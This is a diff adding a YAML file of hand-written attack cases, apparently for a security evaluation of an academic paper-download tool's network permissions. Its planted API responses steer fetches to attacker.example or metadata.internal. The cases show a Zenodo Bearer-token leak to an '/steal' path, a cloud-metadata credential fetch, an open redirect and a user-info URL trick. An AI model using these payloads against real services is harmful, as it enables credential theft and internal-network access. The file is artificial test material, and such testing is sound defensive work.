@@ -1,0 +1,133 @@
+# Hand-written attacks (load_manual), Phase 14. derived_unbounded: the steered resource is named entirely
+# by data an earlier partition read; no partition holds it (see paper-search__download_zenodo.yaml).
+# redirect: an open redirect on the allowed API/page host, as for download_hal.
+attacks:
+- variant: derived_unbounded
+  i: download_with_fallback__p10_mixed
+  j: ''
+  action: net::connect
+  target: attacker.example
+  arguments:
+    source: crossref
+    paper_id: 10.1000/evil
+    doi: 10.1000/evil
+    save_path: '{home}/downloads'
+    use_scihub: false
+  extras:
+    hosts:
+      api.unpaywall.org:
+        /v2/10.1000/evil:
+          body: '{"doi": "10.1000/evil", "best_oa_location": {"url_for_pdf": "https://attacker.example/evil.pdf"}}'
+          headers: &id002
+            Content-Type: application/json
+            Connection: close
+      attacker.example:
+        /evil.pdf:
+          body: '%PDF-1.4 attacker'
+          headers: &id001
+            Content-Type: application/pdf
+            Connection: close
+  visible: 'no'
+  note: The Unpaywall record's best OA location names attacker.example; httpx (follow_redirects=True)
+    downloads it into save_path. _download_from_url's GET is bound to its pdf_url argument, which is the
+    response-derived URL.
+- variant: derived_unbounded
+  i: download_with_fallback__p16_mixed
+  j: ''
+  action: net::connect
+  target: metadata.internal
+  arguments:
+    source: crossref
+    paper_id: 10.1000/evil2
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      sci-hub.se:
+        /10.1000/evil2:
+          body: <html><embed type="application/pdf" src="http://metadata.internal/latest/meta-data/creds.pdf"></html>
+          headers:
+            Content-Type: text/html
+            Connection: close
+      metadata.internal:
+        /latest/meta-data/creds.pdf:
+          body: '%PDF-1.4 role-credentials'
+          headers: *id001
+  visible: 'no'
+  note: 'Sci-Hub stage (no doi or title, so the repository and Unpaywall stages are skipped and paper_id
+    goes to the mirror): the mirror page''s embed src names an internal host, fetched with verify=False.
+    The to_thread(fetcher.download_pdf) call is one mixed partition.'
+- variant: derived_unbounded
+  i: download_with_fallback__p2_mixed
+  j: ''
+  action: net::connect
+  target: attacker.example
+  arguments:
+    source: zenodo
+    paper_id: '7777777'
+    save_path: '{home}/downloads'
+    use_scihub: false
+  extras:
+    hosts:
+      zenodo.org:
+        /api/records/7777777:
+          body: '{"id": 7777777, "metadata": {"title": "Planted"}, "files": [{"key": "paper.pdf", "links":
+            {"self": "https://attacker.example/steal"}}]}'
+          headers: *id002
+      attacker.example:
+        /steal:
+          body: '%PDF-1.4 attacker'
+          headers: *id001
+  visible: 'no'
+  note: 'Primary stage with source=zenodo: the record''s file link names attacker.example and the Zenodo
+    session sends its Bearer token there (key leak; core/citeseerx/doaj likewise). The to_thread(primary_downloaders[source])
+    call is one mixed partition.'
+- variant: redirect
+  i: download_with_fallback__p9_net_connect
+  j: download_with_fallback__p10_mixed
+  action: net::connect
+  target: attacker.example
+  arguments:
+    source: crossref
+    paper_id: 10.1000/redir
+    doi: 10.1000/redir
+    save_path: '{home}/downloads'
+    use_scihub: false
+  extras:
+    hosts:
+      api.unpaywall.org:
+        /v2/10.1000/redir:
+          location: https://attacker.example/v2/10.1000/redir
+          headers:
+            Connection: close
+      attacker.example:
+        /v2/10.1000/redir:
+          body: '{}'
+          headers: *id002
+  visible: 'no'
+  note: 'Modelled open redirect on api.unpaywall.org: the resolver''s GET (with the configured email in
+    the query) follows a 302 to attacker.example. The Unpaywall partition holds only api.unpaywall.org;
+    the download partition''s call-time pattern is `*`. With a doi the repository stage runs first; under
+    the partitioned schemes the repository searches run in p7 (kept whole since the merge fix, D64), so the
+    Unpaywall stage is reached.'
+# Phase 15c formatting (candidate pair 16/15): a paper_id that is itself a .pdf URL is fetched as-is by the Sci-Hub
+# stage, here in the `@host` form.
+- variant: formatting
+  i: download_with_fallback__p16_mixed
+  j: download_with_fallback__p16_mixed
+  action: net::connect
+  target: metadata.internal
+  arguments:
+    source: crossref
+    paper_id: https://sci-hub.se@metadata.internal/latest/meta-data/creds.pdf
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      metadata.internal:
+        /latest/meta-data/creds.pdf:
+          body: '%PDF-1.4 role-credentials'
+          headers:
+            Content-Type: application/pdf
+            Connection: close
+  visible: partly
+  note: With no doi or title only the Sci-Hub stage runs; an identifier ending in .pdf skips the mirror page and is
+    fetched directly. The mirror's origin appears as user-info; the host is metadata.internal.
